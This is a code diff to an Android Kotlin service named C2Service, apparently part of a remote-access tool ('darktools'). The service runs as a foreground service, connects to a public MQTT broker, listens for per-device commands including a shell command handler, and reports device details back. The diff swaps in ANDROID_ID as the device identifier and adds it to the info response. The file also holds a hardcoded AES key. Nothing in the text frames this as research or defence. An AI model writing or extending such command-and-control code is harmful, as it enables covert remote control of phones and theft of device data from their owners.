@@ -1,4 +1,3 @@
-// android/app/src/main/java/com/dark/deviceinfo/C2Service.kt
 package com.dark.deviceinfo
 
 import android.app.*
@@ -6,6 +5,7 @@ import android.content.Context
 import android.content.Intent
 import android.os.Build
 import android.os.IBinder
+import android.provider.Settings
 import android.util.Base64
 import org.eclipse.paho.android.service.MqttAndroidClient
 import org.eclipse.paho.client.mqttv3.*
@@ -18,13 +18,17 @@ import javax.crypto.spec.SecretKeySpec
 class C2Service : Service() {
     private lateinit var mqttClient: MqttAndroidClient
     private val broker = "tcp://broker.emqx.io:1883"
-    private val deviceId = Build.SERIAL + "_" + Build.MODEL.replace(" ", "_")
-    private val topicCmd = "darktools/$deviceId/cmd"
-    private val topicRes = "darktools/$deviceId/res"
-    private val aesKey = "0123456789abcdef0123456789abcdef"
+    private lateinit var deviceId: String
+    private lateinit var topicCmd: String
+    private lateinit var topicRes: String
+    private val aesKey = "0123456789abcdef0123456789abcdef" // 32 byte AES-256 key
 
     override fun onCreate() {
         super.onCreate()
+        deviceId = Settings.Secure.getString(contentResolver, Settings.Secure.ANDROID_ID) ?: UUID.randomUUID().toString().take(8)
+        topicCmd = "darktools/$deviceId/cmd"
+        topicRes = "darktools/$deviceId/res"
+        
         startForeground(1, buildNotification())
         connectMqtt()
     }
@@ -84,7 +88,7 @@ class C2Service : Service() {
                     sendResponse("shell", "Error: ${e.message}")
                 }
             }
-            "info" -> sendResponse("info", "Model: ${Build.MODEL}\nAndroid: ${Build.VERSION.RELEASE}")
+            "info" -> sendResponse("info", "Model: ${Build.MODEL}\nAndroid: ${Build.VERSION.RELEASE}\nID: $deviceId")
             else -> sendResponse("error", "Unknown command")
         }
     }
